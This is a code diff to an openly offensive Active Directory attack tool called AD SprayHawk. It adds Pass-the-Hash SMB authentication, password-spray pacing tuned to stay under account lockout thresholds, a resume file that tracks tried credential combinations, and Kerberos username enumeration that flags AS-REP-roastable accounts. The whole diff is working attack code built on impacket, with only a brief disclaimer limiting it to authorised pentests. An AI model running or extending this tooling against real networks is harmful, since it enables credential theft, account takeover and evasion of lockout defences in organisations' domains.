@@ -9,6 +9,7 @@ YALNIZ icazeli pentest/CTF/lab muhitlerinde istifade ucun.
 import argparse
 import csv
 import json
+import os
 import platform
 import re
 import shutil
@@ -522,12 +523,17 @@ def export_results(path, valid_creds, locked_accounts, disabled_accounts, lang):
     console.print(f"[bold green][+] {t('results_written', lang)} {path}[/bold green]")
 
 
-def try_smb_login(dc_ip, domain, username, password, timeout=5):
+def try_smb_login(dc_ip, domain, username, password, timeout=5, lmhash="", nthash=""):
     if SMBConnection is None:
         return "error", "impacket not installed"
     try:
         conn = SMBConnection(dc_ip, dc_ip, timeout=timeout)
-        conn.login(username, password, domain)
+        if nthash:
+            # Pass-the-Hash: authenticate with the NT (and optional LM) hash
+            # instead of a cleartext password.
+            conn.login(username, "", domain, lmhash=lmhash, nthash=nthash)
+        else:
+            conn.login(username, password, domain)
         conn.logoff()
         return "success", None
     except SMBSessionError as e:
@@ -573,6 +579,136 @@ def try_ldap_login(dc_ip, domain, username, password, timeout=5):
 
 
 PROTOCOL_HANDLERS = {"SMB": try_smb_login, "LDAP": try_ldap_login}
+
+
+# ---------------------------------------------------------------------------
+# Pass-the-Hash: NTLM hash parsing/validation
+# ---------------------------------------------------------------------------
+EMPTY_LM_HASH = "aad3b435b51404eeaad3b435b51404ee"
+_HASH_RE = re.compile(r"^[0-9a-fA-F]{32}$")
+
+
+def parse_ntlm_hash(raw):
+    """
+    Parse an NTLM hash given as 'LMHASH:NTHASH', ':NTHASH' or bare 'NTHASH'.
+    Returns (lmhash, nthash) lowercased. A missing/empty LM half is replaced by
+    the well-known empty-LM constant. Raises ValueError on malformed input.
+    """
+    if not raw or not raw.strip():
+        raise ValueError("empty hash")
+    raw = raw.strip()
+    if ":" in raw:
+        lm, nt = raw.split(":", 1)
+    else:
+        lm, nt = "", raw
+    lm, nt = lm.strip(), nt.strip()
+    if not lm:
+        lm = EMPTY_LM_HASH
+    if not _HASH_RE.match(nt):
+        raise ValueError(f"invalid NT hash (need 32 hex chars): {nt!r}")
+    if not _HASH_RE.match(lm):
+        raise ValueError(f"invalid LM hash (need 32 hex chars): {lm!r}")
+    return lm.lower(), nt.lower()
+
+
+# ---------------------------------------------------------------------------
+# Lockout-aware pacing
+# ---------------------------------------------------------------------------
+def compute_safe_spray_delay(lockout_threshold, observation_window_min, safety_attempts=1):
+    """
+    Seconds to wait between password-spray rounds so that no more than
+    (lockout_threshold - safety_attempts) failed attempts for a single account
+    can fall inside the observation window.
+
+    If the threshold is unknown or <= 1 (effectively instant lockout), returns a
+    conservative value of one full observation window plus a 60s buffer.
+    """
+    window_s = max(0.0, float(observation_window_min)) * 60.0
+    if not lockout_threshold or lockout_threshold <= 1:
+        return window_s + 60.0
+    allowed = max(1, lockout_threshold - safety_attempts)
+    return window_s / allowed
+
+
+# ---------------------------------------------------------------------------
+# Resume / state file
+# ---------------------------------------------------------------------------
+def combo_key(protocol, username, password):
+    return f"{protocol}|{username}|{password}"
+
+
+class SprayState:
+    """Tracks which (protocol, user, secret) combos were already attempted, so an
+    interrupted run can resume without repeating work (and without burning extra
+    lockout budget)."""
+
+    def __init__(self, path):
+        self.path = path
+        self.tried = set()
+        self.found = []
+
+    @classmethod
+    def load(cls, path):
+        state = cls(path)
+        if path and os.path.exists(path):
+            try:
+                with open(path, "r", encoding="utf-8") as f:
+                    data = json.load(f)
+                state.tried = set(data.get("tried", []))
+                state.found = data.get("found", [])
+            except (ValueError, OSError):
+                pass  # corrupt/unreadable state starts fresh rather than crashing
+        return state
+
+    def was_tried(self, protocol, username, password):
+        return combo_key(protocol, username, password) in self.tried
+
+    def mark(self, protocol, username, password):
+        self.tried.add(combo_key(protocol, username, password))
+
+    def mark_found(self, username, password, protocol):
+        self.found.append([username, password, protocol])
+
+    def save(self):
+        tmp = self.path + ".tmp"
+        with open(tmp, "w", encoding="utf-8") as f:
+            json.dump({"tried": sorted(self.tried), "found": self.found}, f, indent=2)
+        os.replace(tmp, self.path)
+
+
+# ---------------------------------------------------------------------------
+# Kerberos username enumeration — error-code classification (pure)
+# ---------------------------------------------------------------------------
+def classify_kerberos_error(err):
+    """
+    Map a Kerberos AS-REQ outcome to a user-state verdict. `err` is the error
+    string/name from an impacket Kerberos exception, or None/"" when an AS-REP
+    was returned (no pre-auth required => valid AND AS-REP-roastable).
+
+    Returns one of: 'valid', 'asrep_roastable', 'invalid', 'locked_or_disabled',
+    'unknown'.
+    """
+    if not err:
+        return "asrep_roastable"
+    e = str(err).upper()
+    if "KDC_ERR_PREAUTH_REQUIRED" in e:
+        return "valid"
+    if "KDC_ERR_C_PRINCIPAL_UNKNOWN" in e:
+        return "invalid"
+    if "KDC_ERR_CLIENT_REVOKED" in e:
+        return "locked_or_disabled"
+    return "unknown"
+
+
+def attempt_login(protocol, args, username, password):
+    """Single login attempt for one (protocol, user, secret), applying
+    Pass-the-Hash for SMB when hashes were supplied. Returns (status, detail)."""
+    if protocol == "SMB" and getattr(args, "nthash", ""):
+        return try_smb_login(
+            args.dc, args.domain, username, password,
+            lmhash=getattr(args, "lmhash", ""), nthash=args.nthash,
+        )
+    return PROTOCOL_HANDLERS[protocol](args.dc, args.domain, username, password)
 
 
 # ---------------------------------------------------------------------------
@@ -678,6 +814,7 @@ def run_password_spray(args, protocols, lang):
     if len(passwords) > 1:
         console.print(f"[bold yellow]{t('warn_multi_pass', lang)}[/bold yellow]")
 
+    state = getattr(args, "_state", None)
     valid_creds, locked_accounts, disabled_accounts = [], [], []
     stats = {"attempts": 0, "total": total_attempts, "valid": 0, "locked": 0, "disabled": 0, "errors": 0,
              "rate": 0.0, "ping_ms": get_ping_ms(args.dc), "ping_samples": []}
@@ -708,14 +845,25 @@ def run_password_spray(args, protocols, lang):
         for pwd_idx, password in enumerate(passwords, start=1):
             for username in users:
                 for protocol in protocols:
-                    status, detail = PROTOCOL_HANDLERS[protocol](args.dc, args.domain, username, password)
+                    if state is not None and state.was_tried(protocol, username, password):
+                        progress.update(task, advance=1)
+                        live.update(render())
+                        continue
+                    status, detail = attempt_login(protocol, args, username, password)
                     stats["attempts"] += 1
                     elapsed = time.time() - start_time
                     stats["rate"] = stats["attempts"] / elapsed if elapsed > 0 else 0
                     stats["detection_index"] = compute_detection_index(stats, args)
 
+                    if state is not None:
+                        state.mark(protocol, username, password)
+                        if stats["attempts"] % 10 == 0:
+                            state.save()
+
                     if status == "success":
                         valid_creds.append((username, password, protocol)); stats["valid"] += 1
+                        if state is not None:
+                            state.mark_found(username, password, protocol)
                     elif status == "locked":
                         if username not in locked_accounts: locked_accounts.append(username)
                         stats["locked"] += 1
@@ -737,6 +885,8 @@ def run_password_spray(args, protocols, lang):
                     if status == "success" and args.stop_on_success:
                         progress.update(task, completed=total_attempts)
                         live.update(render())
+                        if state is not None:
+                            state.save()
                         print_final_summary(valid_creds, locked_accounts, disabled_accounts, stats, start_time, lang)
                         if args.output:
                             export_results(args.output, valid_creds, locked_accounts, disabled_accounts, lang)
@@ -750,6 +900,8 @@ def run_password_spray(args, protocols, lang):
                 console.print(f"[dim]{t('wait_next_pass', lang, s=args.reset_wait)}[/dim]")
                 time.sleep(args.reset_wait)
 
+    if state is not None:
+        state.save()
     print_final_summary(valid_creds, locked_accounts, disabled_accounts, stats, start_time, lang)
     if args.output:
         export_results(args.output, valid_creds, locked_accounts, disabled_accounts, lang)
@@ -827,7 +979,7 @@ def run_brute_force(args, protocols, lang):
                 if stop_all["flag"]:
                     break
                 for protocol in protocols:
-                    status, detail = PROTOCOL_HANDLERS[protocol](args.dc, args.domain, username, password)
+                    status, detail = attempt_login(protocol, args, username, password)
                     stats["attempts"] += 1
                     elapsed = time.time() - start_time
                     stats["rate"] = stats["attempts"] / elapsed if elapsed > 0 else 0
@@ -1042,6 +1194,67 @@ def run_hydra_brute_force(args, lang):
 # ---------------------------------------------------------------------------
 # CLI
 # ---------------------------------------------------------------------------
+def run_user_enum(args, lang):
+    """
+    Kerberos username enumeration via pre-auth AS-REQ probing. For each candidate
+    username it asks the KDC for a ticket; the KDC's error tells us whether the
+    account exists, is disabled/locked, or is AS-REP-roastable (no pre-auth).
+
+    This does NOT send passwords, so it does not increment badPwdCount and does
+    not risk lockout. Requires impacket's Kerberos modules.
+    """
+    console.print(Rule(f"[bold cyan]KERBEROS USER ENUMERATION[/bold cyan]", style="cyan"))
+
+    try:
+        from impacket.krb5 import constants
+        from impacket.krb5.kerberosv5 import getKerberosTGT
+        from impacket.krb5.types import Principal
+    except ImportError:
+        console.print("[bold red][-] impacket Kerberos modules not available (pip install impacket)[/bold red]")
+        sys.exit(1)
+
+    users = load_lines(args.userlist, lang)
+    valid, roastable, invalid, other = [], [], [], []
+
+    table = Table(box=box.SIMPLE_HEAVY, show_header=True, header_style="bold cyan")
+    table.add_column("USER")
+    table.add_column("STATUS")
+
+    for username in users:
+        client = Principal(username, type=constants.PrincipalNameType.NT_PRINCIPAL.value)
+        verdict = "unknown"
+        try:
+            getKerberosTGT(client, "", args.domain, "", "", None, kdcHost=args.dc)
+            verdict = classify_kerberos_error(None)  # AS-REP with no pre-auth
+        except Exception as e:  # impacket raises KerberosError (and others) here
+            verdict = classify_kerberos_error(str(e))
+
+        if verdict == "valid":
+            valid.append(username); color, label = "green", "VALID (exists)"
+        elif verdict == "asrep_roastable":
+            roastable.append(username); color, label = "bold green", "VALID + AS-REP ROASTABLE"
+        elif verdict == "locked_or_disabled":
+            other.append(username); color, label = "yellow", "locked/disabled"
+        elif verdict == "invalid":
+            invalid.append(username); color, label = "dim", "not found"
+        else:
+            other.append(username); color, label = "red", "unknown"
+
+        table.add_row(username, f"[{color}]{label}[/{color}]")
+        time.sleep(args.delay + random.uniform(0, args.jitter))
+
+    console.print(table)
+    console.print(
+        f"\n[bold]Valid:[/bold] {len(valid) + len(roastable)}   "
+        f"[bold green]AS-REP roastable:[/bold green] {len(roastable)}   "
+        f"[dim]Not found:[/dim] {len(invalid)}   [yellow]Other:[/yellow] {len(other)}"
+    )
+
+    if args.output:
+        valid_rows = [(u, "", "KERBEROS") for u in valid + roastable]
+        export_results(args.output, valid_rows, other, invalid, lang)
+
+
 def main():
     parser = argparse.ArgumentParser(
         description="AD SprayHawk - Multi-Mode Attack Engine (EN/AZ/TR)",
@@ -1053,6 +1266,8 @@ def main():
     mode_group.add_argument("--ps", action="store_true", help="Password Spray mode (lockout-safe)")
     mode_group.add_argument("--bf", action="store_true", help="Classic Brute Force mode (1 user)")
     mode_group.add_argument("--hbf", action="store_true", help="Hydra Brute Force mode (hydra wrapper)")
+    mode_group.add_argument("--user-enum", action="store_true",
+                            help="Kerberos username enumeration (no passwords, no lockout risk)")
 
     parser.add_argument("--lang", choices=["en", "az", "tr"], default="en",
                          help="Interface language: en (English), az (Azerbaijani), tr (Turkish). Default: en")
@@ -1087,6 +1302,18 @@ def main():
                               "informational only - never blocks the attack")
     parser.add_argument("-v", "--verbose", action="store_true", help="Show all attempts")
 
+    parser.add_argument("-H", "--hashes", metavar="[LM:]NT",
+                        help="Pass-the-Hash: authenticate with an NTLM hash instead of a password "
+                             "(SMB + --ps only)")
+    parser.add_argument("--auto-pace", action="store_true",
+                        help="Auto-set the wait between spray rounds from --lockout-threshold and "
+                             "--observation-window so attempts stay under the lockout limit")
+    parser.add_argument("--observation-window", type=int, default=30,
+                        help="AD lockout observation window in minutes (used by --auto-pace). Default: 30")
+    parser.add_argument("--state", metavar="FILE",
+                        help="Save/resume progress to this JSON file; already-tried combos are skipped "
+                             "(--ps mode)")
+
     args = parser.parse_args()
     lang = args.lang
 
@@ -1099,6 +1326,48 @@ def main():
     else:
         print_glitch_banner(lang)
     console.print(Rule(style="cyan"))
+
+    # Kerberos user enumeration is a standalone mode (no passwords / protocols).
+    if args.user_enum:
+        if not args.userlist:
+            console.print("[bold red][-] --user-enum requires -U/--userlist[/bold red]"); sys.exit(1)
+        try:
+            run_user_enum(args, lang)
+        except KeyboardInterrupt:
+            console.print(f"\n[bold yellow]{t('stopped_by_user', lang)}[/bold yellow]")
+            sys.exit(0)
+        return
+
+    # Pass-the-Hash setup and validation (SMB + --ps only).
+    args.lmhash = ""
+    args.nthash = ""
+    if args.hashes:
+        if not args.ps:
+            console.print("[bold red][-] Pass-the-Hash (-H) is supported in --ps mode only[/bold red]"); sys.exit(1)
+        if args.ldap or not args.smb:
+            console.print("[bold red][-] Pass-the-Hash (-H) requires --smb (SMB only)[/bold red]"); sys.exit(1)
+        try:
+            args.lmhash, args.nthash = parse_ntlm_hash(args.hashes)
+        except ValueError as e:
+            console.print(f"[bold red][-] {e}[/bold red]"); sys.exit(1)
+        # The hash becomes the single secret sprayed across all users.
+        args.password = args.hashes
+        console.print("[cyan][*] Pass-the-Hash mode: using NT hash instead of a password[/cyan]")
+
+    # Lockout-aware auto-pacing: derive a safe wait between spray rounds.
+    if args.auto_pace:
+        safe = compute_safe_spray_delay(args.lockout_threshold, args.observation_window)
+        if safe > args.reset_wait:
+            args.reset_wait = int(safe)
+        console.print(
+            f"[cyan][*] auto-pace: waiting ~{args.reset_wait}s between password rounds "
+            f"(threshold={args.lockout_threshold or 'unknown'}, window={args.observation_window}m)[/cyan]"
+        )
+
+    # Resume / state file.
+    args._state = SprayState.load(args.state) if args.state else None
+    if args._state is not None and args._state.tried:
+        console.print(f"[cyan][*] resume: {len(args._state.tried)} combos already tried, will skip them[/cyan]")
 
     if args.ps:
         mode = "ps"
